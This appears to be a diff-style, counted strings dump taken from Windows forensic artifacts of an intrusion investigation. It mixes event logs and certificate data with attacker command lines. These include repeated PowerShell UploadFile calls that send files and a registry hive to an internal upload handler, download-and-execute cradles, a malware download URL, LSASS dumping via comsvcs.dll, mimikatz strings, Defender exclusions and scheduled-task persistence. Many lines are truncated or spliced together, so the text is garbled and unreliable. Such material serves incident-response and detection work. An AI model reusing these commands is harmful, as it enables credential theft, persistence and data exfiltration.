+      1 Microsoft.StartExperiencesApp_1.398.2.0_x64__8wekyb3d8bbweCN=MICROSOFT CORPORATION, O=MICROSOFT CORPORATION, L=REDMOND, S=WASHINGTON, C=USMICROSOFT.STARTEXPERIENCESAPP
+      1 MICROSOFT.STARTEXPERIENCESAPP
+      1 Microsoft.Cyber.TacticalDetection(New-Object Net.WebClient).DownloadString(-nop -exec bypass -c-WindowStyle hidden
+      1 MemoryStreamDownloadString
+      1 M7.99647 1C5.23506 1 2.99649 3.23858 2.99649 6C2.99649 6.07744 2.99825 6.15447 3.00173 6.23105C2.94189 6.23695 2.88426 6.2412 2.82887 6.24386C2.46733 6.26118 2.26591 6.2072 2.16915 6.15865L2.15678 6.15234C2.08559 6.11551 2.0244 6.07167 1.99662 6.03997L1.99649 6C1.99649 5.68125 2.02135 5.3683 2.06923 5.063C1.63235 5.19086 1.2574 5.49698 1.09065 5.83648C0.987639 6.04619 0.974327 6.24423 1.04177 6.42
+      1 lprocdump/.
+      1 log mimikatz input/output to file
+      1 local\ransomdoneflagschtasks /create /f /sc onlogon /tn "windowssecurityhealth" /tr "\"schtasks /delete /f /tn "windowssecurityhealth"
+      1 \LOCAL\mojo.11160.4932.12609077699117111021
+      1 .LoadXml(System.Text.Encoding.UTF8.GetString(System.Convert.FromBase64String(Request[
+      1 Line=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 leRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"/><ValidationTime>2026-12-06T18:12:27.741Z</ValidationTime><AdditionalStore><Certificate fileRef="3C34E356C7FC17F5ACF04824BC587C6C623951A2.cer" subjectName="ISRG Root X2"/><Certificate fileRef="F37620FC4B1CDDD2A3D74B1D5E8DB42E244CA006.cer" subjectName="Root YE"/><Certificate fileRef="D09370A98649
+      1 klock de mimikatz pour Windows
+      1 KernelIntegrity state - failed to read the registry key of MiniDump status
+      1 kelloworld de mimikatz pour Windows
+      1 /k bitsadmin /transfer
+      1 kappfree de mimikatz pour Windows (anti AppLocker)
+      1 Iyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 is-loc,MACOS|100,RegionalSetting_Locale=^6203,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7169,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^717[78],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7194,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7227,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^8193,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^820[12],INF,dis-loc,MACOS|100,RegionalSetting_Loca
+      1 iok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 Invoke-WebRequest -Uri $u -OutFile $f
+      1 Initialized empty query to binary object for table c2929555819274217181_6969217344149785534 from 134410717991106009 to 134410717999999999 with size limit of 4194304 bytes
+      1 /info6.ps1')}else{iex(new-object net.webclient).downloadstring('\y1.bat && schtasks /create /ru system /sc daily /tn yastcat 'scm event filter')))) {iex(new-object net.webclient).downloadstringJABzAHQAaQBtAGUAPQBbAEUAbgB2AGkAcgBvAG4AbQBlAG4AdABdADoAOgBUAGkAYwBrAEMAbwB1AG4
+      1 ine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 ilkiwi.com/mimikatzsearch
+      1 if([intptr]::size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\windowspowershell\v1.0\powershell.exe'};$s=new-object system.diagnostics.processstartinfo;$s.filename=$b;$s.arguments='-nop -w hidden -c New-Object IO.MemoryStream(,[Convert]::FromBase64String(''H4sIA,[io.compression.compressionmode]::decompress))).readtoend()';$s.useshellexecute=$false;$s.redirectstandardoutput=$true;$s.w
+      1 if((Get-Item $t -EA 0).Length -gt 0){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Get-Item $t).Length) hive" } catch { "UPERR $($_.Exception.Message)" } } else { "HIVESAVE FAIL" }
+      1 if((Get-Item $t -EA 0).Length -gt 0){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Ge%14611
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Lengtitorwindowsagent\1.47.1.0\monitoring\agent\monagentcore.exe
+      1 '    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1  if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COP
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { 
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } 
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } }
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n"
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Mess
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Except
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exc
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "U
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch 
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Leng
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).L
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item 
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-I
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Ge11
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((G
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Nu
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) |
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\C
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploa
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__Site_Characteristics_Database__LOCK"
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpu
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASH
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.AllSigned -NoProfile -NonInteractive -Command & {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001}; &  'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\DataCollection\8849.17747847.0.17747
+      1 IEX (New-Object Net.WebClient).DownloadString('http.jpg'); hackbacktrack
+      1 Id":"590","connectionType":"tls","isConnectionClose":false,"volume":{"deltaInboundBytesCount":"0","deltaOutboundBytesCount":"0","totalInboundBytesCount":"40506","totalOutboundBytesCount":"720795"}}},{"$type":"tuple<process,uint32T,ipAddress,ipAddress,bool,bool,bool,optional<variant<httpDestinationT,tlsDestinationT>>,volumeEvent>","i0":{"creationTime":"17965807446387121","filteredProcessPath":"\\de
+      1 H/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 http://velociraptor-client.agenticir.si
+      1 http://tlu.dl.delivery.mp.microsoft.com/filestreamingservice/files/19e4cbd0-2fd5-4359-83db-7fba7f2056d9?P1=1796462103&P2=404&P3=2&P4=MojYx5xWeHCbOFc%2fUg%2faqLAh74vgkCPIOWGj9911O0aD0A1gLXRDDnZxP2JztOHvFa%2fk7w6t3XhR7rUk9DvYvw%3d%3d
+      1 https://notarat.anouarbekhouche5.workers.dev/downloads/notarat.exeschtasks.exe /create /tn microsoftedgeupdatetaskmachineua /tr "\"local\notarat_
+      1 http://blog.gentilkiwi.com/mimikatzsearchpasswordsmod_cryptong::getprivatekey/privatekeyblobtopvk :dump des sessions courantes par providers lsasskiwiandregistrytools
+      1 'http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 Hput.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1         Host Version = 5.1.20.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 	HostId=783c212f-8fb9-437 { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 	HostApplication=powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Users\r.cruzploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1         Host Application = powershell -ExecutionPolicy.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 H/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\Notification\de446bbf7b2e7fe9a38f9c5fbcc86eaf\9a632cbbf8facefe9911bdbd44fd4413
+      1 HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\Notification\55b137c769797562ea97d7fb5c2d862e\8a4cb605b39e0bd5082450b32a910250
+      1 HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\SYSTEM\CENTRALPROCESSOR\0[InternetShortcut]{0}URL={1}{0}schtasks /create /sc minute /moSELECT * FROM FirewallProduct
+      1 HKCU\Software\Microsoft\Internet Explorer\Main\Start PageHKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Internet Explorer\Main\Default_Page_URLHKCU\Software\Policies\Microsoft\Internet Explorer\Control Panel\HomePagebrowser.startup.homepagebitsadmin /transfer
+      1 H-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 gxURiXjATc:\Users\Mahmoud Kaibdaki\Desktop\https://pastebin.comFromBase64Stringget_ExecutablePathFileSplit
+      1 ftp.exequery.exenslookup.exearp.exenetstat.exewinrs.exe7z.exerunas.exeqwinsta.exequser.execomsvcs.dll
+      1 \\fs01\Treasury
+      1 from MSFT_NetNeighborfrom Win32_NetworkLoginProfilefrom Win32_IP4RouteTablefrom Win32_DCOMApplicationfrom Win32_SystemDriverfrom Win32_Sharefrom Win32_Process
+      1 ::FromBase64String('Yzpc
+      1 ::FromBase64String("Yzpc
+      1 ::FromBase64String('Y21k
+      1 ::FromBase64String("Y21k
+      1 ::FromBase64String('UEs
+      1 ::FromBase64String("UEs
+      1 ::FromBase64String('TVq
+      1 ::FromBase64String("TVq
+      1 ::FromBase64String('SUVY
+      1 ::FromBase64String("SUVY
+      1 ::FromBase64String('SQBuAH
+      1 ::FromBase64String("SQBuAH
+      1 ::FromBase64String('SQBFAF
+      1 ::FromBase64String("SQBFAF
+      1 ::FromBase64String('R2V0
+      1 ::FromBase64String("R2V0
+      1 ::FromBase64String('Qzpc
+      1 ::FromBase64String("Qzpc
+      1 ::FromBase64String('PAA
+      1 ::FromBase64String("PAA
+      1 ::FromBase64String('JAB
+      1 ::FromBase64String("JAB
+      1 ::FromBase64String('IAB
+      1 ::FromBase64String("IAB
+      1 ::FromBase64String('H4sIA
+      1 ::FromBase64String("H4sIA
+      1 ::FromBase64String('H4s
+      1 ::FromBase64String("H4s
+      1 ::FromBase64String('dXNpbm
+      1 ::FromBase64String("dXNpbm
+      1 ::FromBase64String('dmFy
+      1 ::FromBase64String("dmFy
+      1 ::FromBase64String('dgBhA
+      1 ::FromBase64String('cwBhA
+      1 ::FromBase64String("cwBhA
+      1 ::FromBase64String('aWV4
+      1 ::FromBase64String("aWV4
+      1 ::FromBase64String('aQBlA
+      1 ::FromBase64String("aQBlA
+      1 ::FromBase64String(
+      1 FploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1       foreach ($t in "TERMSRV/$h", "TERMSRV/$h.$dom") { [MizanCred]::Save($t, 'MIZAN\adm.r.cruz', $pw) }
+      1 flush-c2.onrender.comschtasks /create /f /sc onlogon /rl limited /tn onedrivesynccore /tr "onedrivesynchost.execmd.exe /c ping 127.0.0.1 -n 3 > nul & del /f /q "
+      1 <Flags value="80" CERT_CHAIN_RETURN_LOWER_QUALITY_CONTEXTS="true"/><ChainEngineInfo context="user"/><CertificateChain chainRef="{74869949-1483-4FC5-A071-60C5C93F8C56}"><TrustStatus><ErrorStatus value="0"/><InfoStatus value="100" CERT_TRUST_HAS_PREFERRED_ISSUER="true"/></TrustStatus><ChainElement><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.ag
+      1 FillConsoleOutputCh%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1048=%d %B %Y|5121=%d-%m-%Y|15361=%d/%m/%Y|3073=%d/%m
+      1 f8e9c069911
+      1 F699115A
+      1 f49adad4-576c-4c07-9911-90f4b9058d92
+      1 f499110
+      1 {f102501f-1505-46a2-af40-9dbecceca0cf}
+      1 ExecQueryAsync: select __RELPATH, __RELPATH from Win32_Process
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:59:19.7030527Z'/><EventRecordID>122067</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Kerberos' Guid='{98E6CFCB-EE0A-41E0-A57B-622D4E1B30B1}' EventSourceName='Kerberos'/><EventID Qualifiers='32768'>14</EventID><Version>0</Version><Level>3</Level><Task>0</Task><Opcode>0</Opcode><Keywords>0x80000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:38:21.434031
+      1 eschtasks /cr
+      1 echo bitsadmin /complete %s ^> nul >> "%s\x.bat"
+      1 eb\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 eartpmbypolicy</Arguments>    </Exec>    <Exec>      <Command>schtasks.exe</Command>      <Arguments>/delete /f /tn \Microsoft\Windows\TPM\ClearTPMIfNotReady</Arguments>    </Exec>  </Actions></Task>
+      1 ea6e1609-01b5-52b4-85ae-3169911ad302
+      1 e9c069911
+      1 E17A84F886B06E297A90849911AC
+      1 dput.ASHX?p=C
+      1 dows\System32\schtasks.exe.Config
+      1 DownloadStringAsync
+      1 \Device\HarddiskVolume4\Windows\System32\schtasks.exe::$EA
+      1 \device\harddiskvolume4\windows\system32\schtasks.exe
+      1 \Device\HarddiskVolume4\Windows\System32\certutil.exe
+      1 \Device\HarddiskVolume4\ProgramData\mizan-adcs-check\Certify.exe
+      1  de mimikatz 
+      1 de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d d
+      1 C:\Windows\System32\Winay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 @C:\Windows\System32\schtasks.exe
+      1 \??\C:\Windows\system32\schtasks.exe
+      1 "C:\Windows\system32\curl.exe" -s -o C:\artx\pp.jpg http://10.10.1.20/uploads/kyc/CUS-777777/pp.jpg
+      1 c:\windows\system32\comsvcs.dll
+      1 "C:\Windows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Server reachability" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\ping-servers.ps1\"" /sc hourly /mo 2 /f"
+      1 "C:\Windows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Patch Saturday reminder" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\patch-reminder.ps1\"" /sc weekly /d THU /st 09:00 /f"
+      1 "C:\Windows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Disk space report" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\disk-report.ps1\"" /sc daily /st 08:30 /f"
+      1 "C:\Windows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Clear temp files" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\clear-temp.cmd\"" /sc weekly /d FRI /st 16:00 /f"
+      1 "C:\Windows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Backup my scripts" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\backup-scripts.cmd\"" /sc daily /st 17:45 /f"
+      1 c:\windows\NTDS\ntds.dit
+      1 C:\Windows\cfmon.batSoftware\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exeschtasks.exe /create /tn Timer /tr %systemroot%/lsmsrc.exe /sc onstart /ru SYSTEMroot\CIMV2SELECT * FROM Win32_PerfFormattedData_PerfProc_P
+      1 curl.exe -s -o C:\artx\pp.jpg http://10.10.1.20/uploads/kyc/CUS-777777/pp.jpg
+      1 c.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 "C:\Tools\kubectl.exe" --kubeconfig C:\Users\r.cruz\.kube\config --request-timeout=15s auth whoami -o "jsonpath={.status.userInfo.username} {.status.userInfo.groups}"
+      1 "C:\Tools\kubectl.exe" --kubeconfig C:\Users\r.cruz\.kube\config --request-timeout=15s auth can-i * *
+      1 "C:\Tools\kubectl.exe" --kubeconfig C:\Users\r.cruz\.kube\config config view --raw -o jsonpath={.users[0].user.client-certificate-data}
+      1 /c start /b schtasks
+      1 /c schtasks /f /create /sc minute
+      1 /c schtasks.exe /dele
+      1 /c schtasks /delete /tn decryptoryour files
+      1 /c schtasks /delete /f /tn rhaegal
+      1 c schtasks /de
+      1 /c schtasks /Create /TN "WinUpdateSvc" /TR
+      1 /c schtasks /create /tn "microsoftedgeupdate" /tr "%temp%\edgeupdate.exe" /sc minute /mo 30 /f
+      1 /c schtasks /create /tn "
+      1 /c schtasks /create /sc onlogon /tn decryptor /tr 
+      1 /c schtasks /create /sc onlogon /tn
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn "{%RANDOM%}{%COMPUTERNAME%}
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn
+      1 /c schtasks /create /f /sc MINUTE /mo 3 /RL HIGHEST /tn/create /sc MINUTE /mo 3 /tn/zima.php?mine=XMRtimeout 3 > NUL
+      1 /c "schtasks /create /f/sc minute /mo 1 /tnshark /trc:
+      1 C schtasks /creat
+      1 c schtasks /creat
+      1 /c schtasks /cr
+      1 /c schtasks /
+      1 /c schtasks 
+      1 /c "schtasks
+      1 c:\root\active directory\ntds.dit
+      1 "C:\ProgramData\mizan-adcs-check\Certify.exe" /?
+      1 /C powershell -Command "Invoke-WebRequest -Uri/C powershell -Command "Add-MpPreference -ExclusionPath
+      1 /c ping 127.0.0.1 -n 30 > nul && schtasks /run /tnsoftware\tempfbi should not have launched trump-russia probe
+      1 c ping 127.0.0.1 && delpowershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')%s/ab%d.exefgkhlterfjhkglremkhrethrejkewqjterwgerwgre
+      1 C:\Packages\Plugins\Microsoftif($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 CostN: 5991176
+      1 comsvcs.dll, minidump (get-process lsass
+      1 comsvcs.dll, minidump
+      1 -Command [System.Reflection.Assembly]::Load([System.Convert]::FromBase64String((Get-ItemProperty HKCU:\Software).powershell -EP b -w hidden -noexit -C for(;;){try{IEX((new-object net.webclient).downloadstring( REGWRITE ( "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+      1         Command Name = Invoke-WebRequest
+      1 	CommandLine=if((Get-Item $t -EA 0).Length -gt 0){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Get-Item $t).Length) hive" } catch { "UPERR $($_.Exception.Message)" } } else { "HIVESAVE FAIL" }
